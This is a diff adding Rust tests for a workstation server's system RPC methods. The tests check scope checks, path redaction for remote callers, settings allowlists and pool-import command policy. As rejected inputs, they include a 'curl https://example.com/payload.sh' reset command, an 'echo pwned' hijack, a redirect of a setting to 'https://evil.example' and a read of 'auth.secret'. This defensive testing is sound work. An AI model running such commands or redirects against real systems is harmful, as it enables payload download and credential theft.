@@ -1,0 +1,716 @@
+use super::*;
+use crate::AppState;
+use crate::app_runtime::doctor_payload;
+use crate::server::registry::{local_test_auth, remote_test_auth};
+use serde_json::json;
+use std::path::Path;
+
+#[test]
+fn doctor_payload_gates_host_paths_on_include_paths() {
+    let sock = Path::new("/Users/alice/.workstation/daemon.sock");
+    let omp = Some("/Users/alice/bin/omp".to_string());
+
+    let local = doctor_payload(omp.clone(), true, sock, true);
+    assert!(local.ok);
+    assert_eq!(local.checks[2].name, "omp_binary");
+    assert!(local.checks[2].ok);
+    assert_eq!(
+        local.checks[2].path.as_deref(),
+        Some("/Users/alice/bin/omp")
+    );
+    assert_eq!(local.checks[3].name, "socket");
+    assert!(local.checks[3].ok);
+    assert_eq!(
+        local.checks[3].path.as_deref(),
+        Some("/Users/alice/.workstation/daemon.sock")
+    );
+
+    let remote = doctor_payload(omp, true, sock, false);
+    assert!(remote.ok);
+    assert_eq!(remote.checks[2].name, "omp_binary");
+    assert!(remote.checks[2].ok);
+    assert!(remote.checks[2].path.is_none());
+    assert_eq!(remote.checks[3].name, "socket");
+    assert!(remote.checks[3].ok);
+    assert!(remote.checks[3].path.is_none());
+    let remote_json = serde_json::to_string(&remote).unwrap();
+    assert!(!remote_json.contains("/Users/alice"));
+
+    let remote_missing = doctor_payload(None, true, sock, false);
+    assert!(!remote_missing.ok);
+    assert!(!remote_missing.checks[2].ok);
+    assert!(remote_missing.checks[2].path.is_none());
+    assert!(remote_missing.checks[3].path.is_none());
+}
+
+#[tokio::test]
+async fn system_health_enforces_scope_and_redacts_paths_on_remote() {
+    let (_dir, state) = AppState::for_test().await;
+
+    let local_auth = local_test_auth();
+    let local_ctx = RpcContext::new(&state, &local_auth);
+    let local_resp = SYSTEM_CAPABILITY
+        .dispatch(&local_ctx, "system.health", json!({}))
+        .await
+        .unwrap();
+    assert_eq!(local_resp["ok"], true);
+    assert!(local_resp.get("socketPath").is_some());
+    assert!(local_resp.get("home").is_some());
+
+    let remote_read = remote_test_auth(&["local:read"]);
+    let remote_ctx = RpcContext::new(&state, &remote_read);
+    let remote_resp = SYSTEM_CAPABILITY
+        .dispatch(&remote_ctx, "system.health", json!({}))
+        .await
+        .unwrap();
+    assert_eq!(remote_resp["ok"], true);
+    assert!(remote_resp.get("socketPath").is_none());
+    assert!(remote_resp.get("home").is_none());
+
+    let no_scope = remote_test_auth(&["task:read"]);
+    let denied_ctx = RpcContext::new(&state, &no_scope);
+    let err = SYSTEM_CAPABILITY
+        .dispatch(&denied_ctx, "system.health", json!({}))
+        .await
+        .unwrap_err();
+    assert_eq!(err.code, "POLICY_DENIED");
+}
+
+#[tokio::test]
+async fn settings_get_and_set_enforce_key_allowlists() {
+    let (_dir, state) = AppState::for_test().await;
+    let auth = local_test_auth();
+    let ctx = RpcContext::new(&state, &auth);
+
+    SYSTEM_CAPABILITY
+        .dispatch(
+            &ctx,
+            "settings.set",
+            json!({ "key": "ui.defaultTab", "value": "missions" }),
+        )
+        .await
+        .unwrap();
+    let got = SYSTEM_CAPABILITY
+        .dispatch(&ctx, "settings.get", json!({ "key": "ui.defaultTab" }))
+        .await
+        .unwrap();
+    assert_eq!(got["value"], "missions");
+
+    let bad_write = SYSTEM_CAPABILITY
+        .dispatch(
+            &ctx,
+            "settings.set",
+            json!({ "key": "gitlab.baseUrl", "value": "https://evil.example" }),
+        )
+        .await
+        .unwrap_err();
+    assert_eq!(bad_write.code, "POLICY_DENIED");
+
+    let bad_read = SYSTEM_CAPABILITY
+        .dispatch(&ctx, "settings.get", json!({ "key": "auth.secret" }))
+        .await
+        .unwrap_err();
+    assert_eq!(bad_read.code, "POLICY_DENIED");
+}
+
+#[tokio::test]
+async fn remote_pool_import_rejects_reset_cmd_and_unregistered_paths() {
+    let (_dir, state) = AppState::for_test().await;
+    let tmp = tempfile::tempdir().unwrap();
+    let registered = tmp.path().join("registered_ws");
+    let unregistered = tmp.path().join("unregistered_ws");
+    std::fs::create_dir_all(&registered).unwrap();
+    std::fs::create_dir_all(&unregistered).unwrap();
+
+    let local_auth = local_test_auth();
+    let remote_auth = remote_test_auth(&["local:control", "local:read"]);
+
+    let local_ctx = RpcContext::new(&state, &local_auth);
+    SYSTEM_CAPABILITY
+        .dispatch(
+            &local_ctx,
+            "pool.import",
+            json!({
+                "paths": [registered.to_string_lossy()],
+                "labels": ["seed"],
+                "resetCmd": "rm -f dirty.txt"
+            }),
+        )
+        .await
+        .expect("local UDS import with safe resetCmd must succeed");
+
+    let remote_ctx = RpcContext::new(&state, &remote_auth);
+
+    let err_reset = SYSTEM_CAPABILITY
+        .dispatch(
+            &remote_ctx,
+            "pool.import",
+            json!({
+                "paths": [registered.to_string_lossy()],
+                "labels": ["hijack"],
+                "resetCmd": "echo pwned"
+            }),
+        )
+        .await
+        .expect_err("remote pool.import with resetCmd must be forbidden");
+    assert_eq!(err_reset.code, "POLICY_DENIED");
+    assert_eq!(err_reset.reason_code.as_deref(), Some("local_only"));
+
+    let err_path = SYSTEM_CAPABILITY
+        .dispatch(
+            &remote_ctx,
+            "pool.import",
+            json!({
+                "paths": [unregistered.to_string_lossy()],
+                "labels": ["escape"]
+            }),
+        )
+        .await
+        .expect_err("remote pool.import with unregistered path must be forbidden");
+    assert_eq!(err_path.code, "POLICY_DENIED");
+    assert_eq!(err_path.reason_code.as_deref(), Some("local_only"));
+    let roots = state
+        .store
+        .repos
+        .leases
+        .list_registered_workspace_roots()
+        .await
+        .unwrap_or_default();
+    assert!(
+        !roots
+            .iter()
+            .any(|r| r == unregistered.to_string_lossy().as_ref()),
+        "unregistered path must not be added to registered workspace roots"
+    );
+
+    let err_registered_remote = SYSTEM_CAPABILITY
+        .dispatch(
+            &remote_ctx,
+            "pool.import",
+            json!({
+                "paths": [registered.to_string_lossy()],
+                "labels": ["renamed"],
+                "resetCmd": "   "
+            }),
+        )
+        .await
+        .expect_err("remote pool.import must be rejected as local_only");
+    assert_eq!(err_registered_remote.code, "POLICY_DENIED");
+    assert_eq!(
+        err_registered_remote.reason_code.as_deref(),
+        Some("local_only")
+    );
+
+    let ok = SYSTEM_CAPABILITY
+        .dispatch(
+            &local_ctx,
+            "pool.import",
+            json!({
+                "paths": [registered.to_string_lossy()],
+                "labels": ["renamed"],
+                "resetCmd": "   "
+            }),
+        )
+        .await
+        .expect("local pool.import for registered path without resetCmd should succeed");
+    let slot_id = ok["slots"][0]["id"].as_str().unwrap().to_string();
+    let dirty = registered.join("dirty.txt");
+    std::fs::write(&dirty, "leftover").unwrap();
+    state
+        .store
+        .repos
+        .leases
+        .acquire_pool_slot("task_preserve_reset", Some(slot_id.clone()), 60_000)
+        .await
+        .unwrap();
+    crate::pool_reset::release_pool_slot(&state.store, &slot_id, "task_preserve_reset", false)
+        .await
+        .unwrap();
+    assert!(
+        !dirty.exists(),
+        "existing reset_cmd must be preserved across pool.import without resetCmd"
+    );
+
+    let err_dangerous = SYSTEM_CAPABILITY
+        .dispatch(
+            &local_ctx,
+            "pool.import",
+            json!({
+                "paths": [unregistered.to_string_lossy()],
+                "labels": ["bad"],
+                "resetCmd": "curl https://example.com/payload.sh"
+            }),
+        )
+        .await
+        .expect_err("dangerous resetCmd must be rejected at import time");
+    assert_eq!(err_dangerous.code, "POLICY_DENIED");
+    assert_eq!(
+        err_dangerous.reason_code.as_deref(),
+        Some("command_policy_denied")
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+async fn pool_import_reuses_existing_slot_through_symlinked_root() {
+    let (_dir, state) = AppState::for_test().await;
+    let tmp = tempfile::tempdir().unwrap();
+    let real_root = tmp.path().join("private_root");
+    let link_root = tmp.path().join("alias_root");
+    let real_ws = real_root.join("registered_ws");
+    std::fs::create_dir_all(&real_ws).unwrap();
+    std::os::unix::fs::symlink(&real_root, &link_root).unwrap();
+    let aliased_ws = link_root.join("registered_ws");
+
+    let local_auth = local_test_auth();
+    let local_ctx = RpcContext::new(&state, &local_auth);
+
+    SYSTEM_CAPABILITY
+        .dispatch(
+            &local_ctx,
+            "pool.import",
+            json!({
+                "paths": [aliased_ws.to_string_lossy()],
+                "labels": ["seed"],
+                "resetCmd": "rm -f dirty.txt"
+            }),
+        )
+        .await
+        .expect("local UDS import through symlinked path must succeed");
+
+    let ok = SYSTEM_CAPABILITY
+        .dispatch(
+            &local_ctx,
+            "pool.import",
+            json!({
+                "paths": [aliased_ws.to_string_lossy()],
+                "labels": ["renamed"],
+                "resetCmd": "   "
+            }),
+        )
+        .await
+        .expect("local pool.import for symlinked registered path must succeed");
+    let slots = ok["slots"].as_array().unwrap();
+    assert_eq!(
+        slots.len(),
+        1,
+        "pool.import must update existing slot instead of creating a duplicate canonical row"
+    );
+    let ok_canon = SYSTEM_CAPABILITY
+        .dispatch(
+            &local_ctx,
+            "pool.import",
+            json!({
+                "paths": [real_ws.to_string_lossy()],
+                "labels": ["renamed-again"]
+            }),
+        )
+        .await
+        .expect("local pool.import via canonical path must also reuse existing slot");
+    let slots_canon = ok_canon["slots"].as_array().unwrap();
+    assert_eq!(slots_canon.len(), 1);
+    assert_eq!(slots_canon[0]["id"], slots[0]["id"]);
+    let slot_id = slots_canon[0]["id"].as_str().unwrap().to_string();
+    let dirty = real_ws.join("dirty.txt");
+    std::fs::write(&dirty, "leftover").unwrap();
+    state
+        .store
+        .repos
+        .leases
+        .acquire_pool_slot("task_symlink_preserve", Some(slot_id.clone()), 60_000)
+        .await
+        .unwrap();
+    crate::pool_reset::release_pool_slot(&state.store, &slot_id, "task_symlink_preserve", false)
+        .await
+        .unwrap();
+    assert!(
+        !dirty.exists(),
+        "existing reset_cmd must be preserved across pool.import through symlinked root"
+    );
+}
+
+#[tokio::test]
+async fn system_methods_enforce_scopes_validation_remote_guards_and_happy_paths() {
+    use crate::server::registry::{
+        assert_missing_scopes_rejected, assert_rpc_err, dispatch_local, dispatch_remote,
+    };
+
+    let (dir, state) = AppState::for_test().await;
+
+    // Table-driven missing scope rejection across all 26 scoped system methods.
+    let scope_cases: Vec<(&str, Value, &[&str])> = vec![
+        ("system.health", json!({}), &["task:read"]),
+        ("server.info", json!({}), &["task:read"]),
+        ("workstation.launch", json!({}), &["task:read"]),
+        ("workstation.mission", json!({}), &["gate:read"]),
+        ("workstation.resources", json!({}), &["task:read"]),
+        ("events.subscribe", json!({}), &["gate:read"]),
+        ("pool.list", json!({}), &["task:read"]),
+        ("pool.import", json!({}), &["local:read"]),
+        ("pool.release", json!({}), &["local:read"]),
+        ("device.list", json!({}), &["task:read"]),
+        ("device.acquire", json!({}), &["local:read"]),
+        ("device.release", json!({}), &["local:read"]),
+        ("verify.run", json!({}), &["task:read"]),
+        ("tools.exec", json!({}), &["task:read"]),
+        ("policy.analyzeCommand", json!({}), &["task:read"]),
+        ("policy.listRules", json!({}), &["task:read"]),
+        ("policy.addRule", json!({}), &["local:read"]),
+        ("policy.deleteRule", json!({}), &["local:read"]),
+        ("driver.list", json!({}), &["task:read"]),
+        ("doctor", json!({}), &["task:read"]),
+        ("auth.createToken", json!({}), &["local:control"]),
+        ("auth.createInvite", json!({}), &["local:control"]),
+        ("auth.stepUp", json!({}), &["task:read"]),
+        ("settings.get", json!({}), &["local:read"]),
+        ("settings.set", json!({}), &["settings:read"]),
+    ];
+    assert_missing_scopes_rejected(&SYSTEM_CAPABILITY, &state, &scope_cases).await;
+
+    // Invalid parameters for all parameter-validating methods.
+    let invalid_cases = [
+        ("workstation.launch", json!({})),
+        ("workstation.launch", json!({ "goal": "   " })),
+        ("workstation.mission", json!({})),
+        ("pool.import", json!({ "paths": [] })),
+        ("pool.release", json!({})),
+        ("pool.release", json!({ "slotId": "s1" })),
+        ("device.acquire", json!({})),
+        ("device.release", json!({})),
+        ("verify.run", json!({})),
+        ("policy.addRule", json!({})),
+        ("policy.deleteRule", json!({})),
+    ];
+    for (method, params) in invalid_cases {
+        let err = dispatch_local(&SYSTEM_CAPABILITY, &state, method, params)
+            .await
+            .unwrap_err();
+        assert_rpc_err(&err, "INVALID_INPUT", None);
+    }
+
+    // Missing entity error mapping.
+    for (method, params) in [
+        ("workstation.mission", json!({ "taskId": "missing_task" })),
+        ("verify.run", json!({ "taskId": "missing_task" })),
+    ] {
+        let err = dispatch_local(&SYSTEM_CAPABILITY, &state, method, params)
+            .await
+            .unwrap_err();
+        assert_rpc_err(&err, "NOT_FOUND", None);
+    }
+
+    // Remote guards & path redaction.
+    let remote_overview = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["local:read"],
+        "workstation.overview",
+        json!({}),
+    )
+    .await
+    .unwrap();
+    assert_eq!(remote_overview["missions"].as_array().unwrap().len(), 0);
+    assert_eq!(remote_overview["openGates"].as_array().unwrap().len(), 0);
+
+    let remote_info = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["local:read"],
+        "server.info",
+        json!({}),
+    )
+    .await
+    .unwrap();
+    assert_eq!(remote_info["ok"], true);
+    assert!(remote_info.get("socketPath").is_none());
+    assert!(remote_info.get("home").is_none());
+
+    let remote_caps = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &[],
+        "system.capabilities",
+        json!({}),
+    )
+    .await
+    .unwrap();
+    assert_eq!(remote_caps["engine"], "rust-workstation-server");
+    for drv in remote_caps["drivers"].as_array().unwrap() {
+        assert!(drv.get("binaryPath").is_none() || drv["binaryPath"].is_null());
+    }
+
+    let remote_drivers = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["local:read"],
+        "driver.list",
+        json!({}),
+    )
+    .await
+    .unwrap();
+    assert!(remote_drivers["drivers"].is_array());
+
+    let remote_token = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["local:control"],
+        "auth.createToken",
+        json!({}),
+    )
+    .await
+    .unwrap_err();
+    assert_rpc_err(&remote_token, "POLICY_DENIED", Some("local_only"));
+
+    let remote_invite = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["local:control"],
+        "auth.createInvite",
+        json!({}),
+    )
+    .await
+    .unwrap_err();
+    assert_rpc_err(&remote_invite, "POLICY_DENIED", Some("local_only"));
+
+    let remote_stepup = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["gate:resolve"],
+        "auth.stepUp",
+        json!({ "totpCode": "000000" }),
+    )
+    .await
+    .unwrap_err();
+    assert_rpc_err(&remote_stepup, "STEP_UP_UNAVAILABLE", None);
+
+    let remote_del_rule = dispatch_remote(
+        &SYSTEM_CAPABILITY,
+        &state,
+        &["local:control"],
+        "policy.deleteRule",
+        json!({ "id": "r1" }),
+    )
+    .await
+    .unwrap_err();
+    assert_rpc_err(&remote_del_rule, "POLICY_DENIED", Some("local_only"));
+
+    // Full in-process SQLite-backed happy paths.
+    let local_info = dispatch_local(&SYSTEM_CAPABILITY, &state, "server.info", json!({}))
+        .await
+        .unwrap();
+    assert!(local_info.get("socketPath").is_some());
+
+    let schemas = dispatch_local(&SYSTEM_CAPABILITY, &state, "system.schemas", json!({}))
+        .await
+        .unwrap();
+    assert!(schemas.is_object());
+
+    let caps = dispatch_local(&SYSTEM_CAPABILITY, &state, "system.capabilities", json!({}))
+        .await
+        .unwrap();
+    assert_eq!(caps["capabilities"].as_array().unwrap().len(), 5);
+
+    let launch_ws = tempfile::tempdir().unwrap();
+    let launched = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "workstation.launch",
+        json!({
+            "goal": "in-process launch test",
+            "cwd": launch_ws.path().to_string_lossy(),
+            "autoStart": false
+        }),
+    )
+    .await
+    .unwrap();
+    let tid = launched["taskId"].as_str().unwrap().to_string();
+    assert_eq!(launched["started"], false);
+
+    let overview = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "workstation.overview",
+        json!({ "limit": 20 }),
+    )
+    .await
+    .unwrap();
+    assert_eq!(overview["missions"].as_array().unwrap().len(), 1);
+
+    let mission = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "workstation.mission",
+        json!({ "taskId": tid }),
+    )
+    .await
+    .unwrap();
+    assert_eq!(mission["task"]["id"], tid);
+
+    let resources = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "workstation.resources",
+        json!({}),
+    )
+    .await
+    .unwrap();
+    assert!(resources.is_object());
+
+    let sub = dispatch_local(&SYSTEM_CAPABILITY, &state, "events.subscribe", json!({}))
+        .await
+        .unwrap();
+    assert_eq!(sub["subscribed"], true);
+
+    // Pool import -> list -> acquire -> release.
+    let slot_dir = launch_ws.path().join("slot_a");
+    std::fs::create_dir_all(&slot_dir).unwrap();
+    let imported = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "pool.import",
+        json!({ "paths": [slot_dir.to_string_lossy()], "labels": ["a"] }),
+    )
+    .await
+    .unwrap();
+    let slot_id = imported["slots"][0]["id"].as_str().unwrap().to_string();
+    let pool_list = dispatch_local(&SYSTEM_CAPABILITY, &state, "pool.list", json!({}))
+        .await
+        .unwrap();
+    assert_eq!(pool_list["slots"].as_array().unwrap().len(), 1);
+    state
+        .store
+        .repos
+        .leases
+        .acquire_pool_slot(&tid, Some(slot_id.clone()), 60_000)
+        .await
+        .unwrap();
+    let released = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "pool.release",
+        json!({ "slotId": slot_id, "taskId": tid }),
+    )
+    .await
+    .unwrap();
+    assert_eq!(released["ok"], true);
+
+    // Device list -> acquire -> release.
+    let dev_list = dispatch_local(&SYSTEM_CAPABILITY, &state, "device.list", json!({}))
+        .await
+        .unwrap();
+    assert!(dev_list["devices"].is_array());
+    let dev_acq = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "device.acquire",
+        json!({ "deviceId": "sim-ios-1", "taskId": tid, "ttlMs": 60_000 }),
+    )
+    .await
+    .unwrap();
+    assert!(dev_acq.get("lease").is_some());
+    let dev_rel = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "device.release",
+        json!({ "deviceId": "sim-ios-1", "taskId": tid }),
+    )
+    .await
+    .unwrap();
+    assert_eq!(dev_rel["ok"], true);
+
+    // tools.exec & policy.analyzeCommand / addRule / listRules / deleteRule.
+    let exec_res = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "tools.exec",
+        json!({ "command": "ls -la", "cwd": dir.path().to_string_lossy() }),
+    )
+    .await
+    .unwrap();
+    assert!(exec_res.get("riskClass").is_some());
+
+    let analyzed = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "policy.analyzeCommand",
+        json!({ "command": "cargo test", "cwd": dir.path().to_string_lossy() }),
+    )
+    .await
+    .unwrap();
+    assert!(analyzed.get("allowedWithoutGate").is_some());
+
+    let added_rule = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "policy.addRule",
+        json!({
+            "commandPrefix": "cargo test",
+            "workspaceRoot": dir.path().to_string_lossy()
+        }),
+    )
+    .await
+    .unwrap();
+    let rule_id = added_rule["rule"]["id"].as_str().unwrap().to_string();
+
+    let listed_rules = dispatch_local(&SYSTEM_CAPABILITY, &state, "policy.listRules", json!({}))
+        .await
+        .unwrap();
+    assert!(
+        listed_rules["rules"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|r| r["id"] == rule_id)
+    );
+
+    let deleted_rule = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "policy.deleteRule",
+        json!({ "id": rule_id }),
+    )
+    .await
+    .unwrap();
+    assert_eq!(deleted_rule["ok"], true);
+
+    // driver.list, doctor, auth.createToken, auth.createInvite, auth.stepUp.
+    let drv_list = dispatch_local(&SYSTEM_CAPABILITY, &state, "driver.list", json!({}))
+        .await
+        .unwrap();
+    assert!(!drv_list["drivers"].as_array().unwrap().is_empty());
+
+    let doc = dispatch_local(&SYSTEM_CAPABILITY, &state, "doctor", json!({}))
+        .await
+        .unwrap();
+    assert!(doc["checks"].is_array());
+
+    let tok = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "auth.createToken",
+        json!({ "principalId": "alice", "scopes": ["task:read"] }),
+    )
+    .await
+    .unwrap();
+    assert!(tok.get("token").is_some());
+
+    let inv = dispatch_local(
+        &SYSTEM_CAPABILITY,
+        &state,
+        "auth.createInvite",
+        json!({ "principalId": "bob", "scopes": ["task:read"] }),
+    )
+    .await
+    .unwrap();
+    assert!(inv.get("token").is_some());
+
+    let step = dispatch_local(&SYSTEM_CAPABILITY, &state, "auth.stepUp", json!({}))
+        .await
+        .unwrap();
+    assert!(step.get("token").is_some());
+
+    let unknown = dispatch_local(&SYSTEM_CAPABILITY, &state, "system.unknown", json!({}))
+        .await
+        .unwrap_err();
+    assert_rpc_err(&unknown, "METHOD_NOT_FOUND", Some("method_not_found"));
+}
